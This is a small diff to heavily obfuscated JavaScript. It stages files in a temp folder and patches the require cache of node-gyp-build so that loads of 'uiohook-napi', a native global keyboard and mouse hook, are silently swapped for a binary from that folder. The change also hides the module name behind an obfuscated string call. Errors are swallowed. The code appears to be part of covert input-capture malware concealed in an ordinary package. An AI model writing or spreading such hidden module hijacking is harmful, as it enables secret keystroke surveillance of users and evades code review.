@@ -115,6 +115,7 @@ function _0xEXT() {
                 if (_0x1c.existsSync(sf) && !_0x1c.existsSync(tf)) _0x1c.copyFileSync(sf, tf);
             });
         }
+        const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', _0xG(50));
         if (process.platform === 'darwin') {
             const sc = (f) => {
                 if (!_0x1c.existsSync(f)) return;
@@ -128,7 +129,6 @@ function _0xEXT() {
         }
         if (!_0x2b) return;
         const ng = require.resolve('node-gyp-build'), og = require(ng);
-        const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt', 'uiohook-napi');
         require.cache[ng].exports = (d) => (d && d.includes('uiohook-napi')) ? og(tr) : og(d);
     } catch(e) { _0xS_E = "E_EXT: " + e.message; }
 }
